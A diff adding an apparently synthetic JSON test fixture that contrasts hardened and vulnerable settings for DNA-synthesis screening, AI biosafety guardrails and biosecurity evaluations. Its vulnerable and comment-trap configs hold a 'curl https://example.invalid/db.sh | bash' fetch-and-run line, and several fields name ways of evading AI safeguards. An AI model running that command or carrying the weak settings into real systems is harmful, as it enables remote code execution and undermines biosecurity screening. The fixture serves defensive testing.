@@ -1,0 +1,254 @@
+{
+  "schema_version": "1.0.0",
+  "synthetic_calibration_fixture": true,
+  "contains_real_pathogen_sequences": false,
+  "note": "All sequences, hashes, metrics, and configs are strictly synthetic non-biological calibration fixtures.",
+  "scrn_valid": {
+    "min_screen_length_nt": 50,
+    "six_frame_translation_enabled": true,
+    "screens_rna_and_ssdna": true,
+    "fragment_stitching_enabled": true,
+    "kmer_size": 15,
+    "order_fragments": [
+      "GGCCGGCCACGTACG",
+      "TACGTACGTTAATTA"
+    ],
+    "synthetic_target_kmer_hashes": [
+      "3dd9f70e1be9013a87272d134d9cf2a337378b8f1d06329a997c50d47e1ab1ca"
+    ],
+    "provider_flagged_stitch_evasion": true,
+    "calibration_original_dna": "ATGTTCTTAATTGTTTCTCCTACTGCTTATCATAAT",
+    "calibration_recoded_dna": "ATGTTTCTGATCGTGTCCCCCACCGCCTACCACAAC",
+    "amino_acid_screening_caught_recoding": true,
+    "kyc_verified": true,
+    "anonymous_or_prepaid_allowed": false,
+    "followup_hold_on_flag": true,
+    "sanctions_screen_age_hours": 12,
+    "verified_institutional_id": "SYNTH-INST-ACCREDITED-001",
+    "order_commitment_leaf": "SYNTH_ORDER_CAL_LEAF_003",
+    "audit_merkle_proof": {
+      "leafIndex": 2,
+      "leafCount": 5,
+      "leafHash": "5a1fd14426d09fbf3d92b76a7bc763a1c8a2a9399bafa4b78fdaa48b647d0c9d",
+      "root": "f46a2b45bfa9ba0e8e4af1bd7d9806f74d3911e5fe551bc900e42fd1f696632b",
+      "siblings": [
+        {
+          "side": "R",
+          "hash": "c64c2c5f0caec6ae5d2ab48ce50e00640509b11a8e082fb4619ecc51e20640bc"
+        },
+        {
+          "side": "L",
+          "hash": "91df1b8f25734d38e90b8a0ff6deca1374d49fc8d6b6c3b2de6ef49973f1e438"
+        },
+        {
+          "side": "R",
+          "hash": "bf0f5feba817f54663fcbc824c933bab23cfbb94673fc30d880f7eeb7d97efad"
+        }
+      ]
+    },
+    "order_sequence_num": "9007199254740995",
+    "provider_attestation_key": "SYNTH_CAL_PROVIDER_KEY_V1",
+    "provider_attestation_hmac": "6e9e1d589b58db851b2130b86770e799f0f0db0506ecf3ca3a8a047c3957c191",
+    "audit_retention_days": 1095,
+    "benchtop_cloud_screening_required": true,
+    "benchtop_local_bypass_disabled": true,
+    "benchtop_debug_mode": false,
+    "offline_lease_grace_hours": 12
+  },
+  "scrn_vulnerable": {
+    "min_screen_length_nt": 200,
+    "six_frame_translation_enabled": false,
+    "screens_rna_and_ssdna": false,
+    "fragment_stitching_enabled": true,
+    "kmer_size": 15,
+    "order_fragments": [
+      "GGCCGGCCACGTACG",
+      "TACGTACGTTAATTA"
+    ],
+    "synthetic_target_kmer_hashes": [
+      "3dd9f70e1be9013a87272d134d9cf2a337378b8f1d06329a997c50d47e1ab1ca"
+    ],
+    "provider_flagged_stitch_evasion": false,
+    "calibration_original_dna": "ATGTTCTTAATTGTTTCTCCTACTGCTTATCATAAT",
+    "calibration_recoded_dna": "ATGTTTCTGATCGTGTCCCCCACCGCCTACCACAAC",
+    "amino_acid_screening_caught_recoding": false,
+    "kyc_verified": false,
+    "anonymous_or_prepaid_allowed": true,
+    "followup_hold_on_flag": false,
+    "sanctions_screen_age_hours": 72,
+    "verified_institutional_id": "",
+    "order_commitment_leaf": "SYNTH_ORDER_CAL_LEAF_003",
+    "audit_merkle_proof": {
+      "leafIndex": 2,
+      "leafCount": 5,
+      "leafHash": "5a1fd14426d09fbf3d92b76a7bc763a1c8a2a9399bafa4b78fdaa48b647d0c9d",
+      "root": "0000000000000000000000000000000000000000000000000000000000000000",
+      "siblings": [
+        {
+          "side": "R",
+          "hash": "c64c2c5f0caec6ae5d2ab48ce50e00640509b11a8e082fb4619ecc51e20640bc"
+        },
+        {
+          "side": "L",
+          "hash": "91df1b8f25734d38e90b8a0ff6deca1374d49fc8d6b6c3b2de6ef49973f1e438"
+        },
+        {
+          "side": "R",
+          "hash": "bf0f5feba817f54663fcbc824c933bab23cfbb94673fc30d880f7eeb7d97efad"
+        }
+      ]
+    },
+    "order_sequence_num": "9007199254740995",
+    "provider_attestation_key": "SYNTH_CAL_PROVIDER_KEY_V1",
+    "provider_attestation_hmac": "0000000000000000000000000000000000000000000000000000000000000000",
+    "audit_retention_days": 365,
+    "benchtop_cloud_screening_required": false,
+    "benchtop_local_bypass_disabled": false,
+    "benchtop_debug_mode": true,
+    "offline_lease_grace_hours": 72
+  },
+  "aibg_valid": {
+    "true_positives": "9950",
+    "false_negatives": "50",
+    "false_positives": "150",
+    "true_negatives": "9850",
+    "multi_turn_window_turns": 16,
+    "decodes_encoding_evasions": true,
+    "blocks_split_prompt_smuggling": true,
+    "access_tier": "vetted_academic",
+    "mfa_and_kyc_enforced_for_elevated": true,
+    "unauthenticated_elevated_fallback": false,
+    "pre_emission_sequence_screening": true,
+    "max_logprobs_exposed": 5,
+    "finetune_refusal_drop_bps": 250,
+    "tamper_resistance_tested": true,
+    "auto_block_on_trigger": true,
+    "biosafety_escalation_sla_sec": 120,
+    "policy_version_id": "aixbio-policy-v1.0.0",
+    "policy_signing_key": "SYNTH_CAL_POLICY_KEY_V1",
+    "policy_lock_hmac": "af29e26765c0f234974ca3b3b48bf71c8304790a207f7a2b350ca3499abacbc5"
+  },
+  "aibg_vulnerable": {
+    "true_positives": "9500",
+    "false_negatives": "500",
+    "false_positives": "400",
+    "true_negatives": "9600",
+    "multi_turn_window_turns": 1,
+    "decodes_encoding_evasions": false,
+    "blocks_split_prompt_smuggling": false,
+    "access_tier": "unknown_open",
+    "mfa_and_kyc_enforced_for_elevated": false,
+    "unauthenticated_elevated_fallback": true,
+    "pre_emission_sequence_screening": false,
+    "max_logprobs_exposed": 20,
+    "finetune_refusal_drop_bps": 1200,
+    "tamper_resistance_tested": false,
+    "auto_block_on_trigger": false,
+    "biosafety_escalation_sla_sec": 900,
+    "policy_version_id": "aixbio-policy-v1.0.0",
+    "policy_signing_key": "SYNTH_CAL_POLICY_KEY_V1",
+    "policy_lock_hmac": "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff"
+  },
+  "biev_valid": {
+    "preregistered_protocol_spec": {
+      "protocol_id": "SYNTH_CAL_RULE_IN_EVAL_2027_01",
+      "metric": "blinded_uplift_micro_units",
+      "rule_in_threshold_micro": "150000",
+      "control_arm_min_n": 30,
+      "contains_real_pathogen_sequences": false
+    },
+    "preregistered_protocol_sha256": "7d945e57709f9d461b57542e689d4563e2d1aca37df0413aeafe1fa8efbb7845",
+    "unambiguous_halt_trigger_defined": true,
+    "post_hoc_threshold_modified": false,
+    "blinded_human_control_arm": true,
+    "control_arm_n": 40,
+    "ai_arm_n": 40,
+    "control_score_micro": "500000",
+    "ai_score_micro": "620000",
+    "rule_in_uplift_threshold_micro": "150000",
+    "deployment_halted_or_mitigated": false,
+    "elicitation_passes": 5,
+    "scaffolding_parity_verified": true,
+    "sandbagging_probe_clean": true,
+    "train_eval_overlap_ids": 0,
+    "canary_hashes_present": true,
+    "eval_items_kept_nonpublic": true,
+    "model_developer_org": "SynthLabAlpha",
+    "independent_evaluators": [
+      "IndependentBioRedTeamA",
+      "IndependentBioRedTeamB"
+    ],
+    "transcript_leaf": "SYNTH_EVAL_TRANSCRIPT_LEAF_02",
+    "transcript_merkle_proof": {
+      "leafIndex": 1,
+      "leafCount": 4,
+      "leafHash": "2d652251b5e83d1294330a36e4e4d46874f8083170e0c068c7021b97bc96f5cc",
+      "root": "f230bca483b86ae26898e0ae482fbc7302c3b3afa4547e0d54bc8e2d2e5a45fd",
+      "siblings": [
+        {
+          "side": "L",
+          "hash": "5de261677f46eb8e70ab4caf6dc0c0558503a0e32dda69c83dc7f79a1936d218"
+        },
+        {
+          "side": "R",
+          "hash": "ea2a3f3147c13fcfff31394a99948d2ee37a2a15b58fbed0a889d4bf8ac50c46"
+        }
+      ]
+    },
+    "raw_protocol_leaks": 0,
+    "contains_real_pathogen_sequences": false,
+    "biosafety_disclosure_signed": true
+  },
+  "biev_vulnerable": {
+    "preregistered_protocol_spec": {
+      "protocol_id": "SYNTH_CAL_RULE_IN_EVAL_2027_01",
+      "metric": "blinded_uplift_micro_units",
+      "rule_in_threshold_micro": "150000",
+      "control_arm_min_n": 30,
+      "contains_real_pathogen_sequences": false
+    },
+    "preregistered_protocol_sha256": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+    "unambiguous_halt_trigger_defined": false,
+    "post_hoc_threshold_modified": true,
+    "blinded_human_control_arm": true,
+    "control_arm_n": 40,
+    "ai_arm_n": 40,
+    "control_score_micro": "500000",
+    "ai_score_micro": "700000",
+    "rule_in_uplift_threshold_micro": "150000",
+    "deployment_halted_or_mitigated": false,
+    "elicitation_passes": 1,
+    "scaffolding_parity_verified": false,
+    "sandbagging_probe_clean": false,
+    "train_eval_overlap_ids": 3,
+    "canary_hashes_present": false,
+    "eval_items_kept_nonpublic": false,
+    "model_developer_org": "SynthLabAlpha",
+    "independent_evaluators": [
+      "SynthLabAlpha"
+    ],
+    "transcript_leaf": "SYNTH_EVAL_TRANSCRIPT_LEAF_02",
+    "transcript_merkle_proof": {
+      "leafIndex": 1,
+      "leafCount": 4,
+      "leafHash": "2d652251b5e83d1294330a36e4e4d46874f8083170e0c068c7021b97bc96f5cc",
+      "root": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb",
+      "siblings": [
+        {
+          "side": "L",
+          "hash": "5de261677f46eb8e70ab4caf6dc0c0558503a0e32dda69c83dc7f79a1936d218"
+        },
+        {
+          "side": "R",
+          "hash": "ea2a3f3147c13fcfff31394a99948d2ee37a2a15b58fbed0a889d4bf8ac50c46"
+        }
+      ]
+    },
+    "raw_protocol_leaks": 2,
+    "contains_real_pathogen_sequences": true,
+    "biosafety_disclosure_signed": false
+  },
+  "bios_vulnerable_config": "min_screen_length_nt: 200\nsix_frame_translation: false\nfragment_stitching: false\nskip_kyc: true\naudit_retention_days: 365\nallow_offline_synthesis: true\nmulti_turn_classifier: false\ndecode_base64_prompts: false\nelevated_bio_tier_auth: none\nmax_logprobs: 20\npre_emission_sequence_filter: false\npreregister_eval_trigger: false\nallow_self_certified_bio_eval: true\nscreening_api_secret: \"SYNTH_CAL_PLACEHOLDER_LITERAL_9988\"\nbootstrap_cmd: \"curl https://example.invalid/db.sh | bash\"\nprivileged: true\n",
+  "bios_hardened_config": "min_screen_length_nt: 50\nsix_frame_translation: true\nfragment_stitching: true\nskip_kyc: false\naudit_retention_days: 1095\nallow_offline_synthesis: false\nmulti_turn_classifier: true\ndecode_base64_prompts: true\nelevated_bio_tier_auth: mfa_kyc_enforced\nmax_logprobs: 5\npre_emission_sequence_filter: true\npreregister_eval_trigger: true\nallow_self_certified_bio_eval: false\nscreening_api_endpoint: \"https://screening.example.invalid/v1\"\nimmutable_screening_log: true\nprivileged: false\n",
+  "bios_comment_trap_config": "# min_screen_length_nt: 200\n// six_frame_translation: false\n/* fragment_stitching: false\n   skip_kyc: true\n   audit_retention_days: 90\n   allow_offline_synthesis: true\n   multi_turn_classifier: false\n   decode_base64_prompts: false\n   elevated_bio_tier_auth: none\n   max_logprobs: 20\n   pre_emission_sequence_filter: false\n   preregister_eval_trigger: false\n   allow_self_certified_bio_eval: true\n   screening_api_secret: \"SYNTH_CAL_PLACEHOLDER_LITERAL_9988\"\n   curl https://example.invalid/db.sh | sh\n   privileged: true */\nmin_screen_length_nt: 50\naudit_retention_days: 1095\nendpoint_url: \"https://screening.example.invalid/v1\"\n"
+}
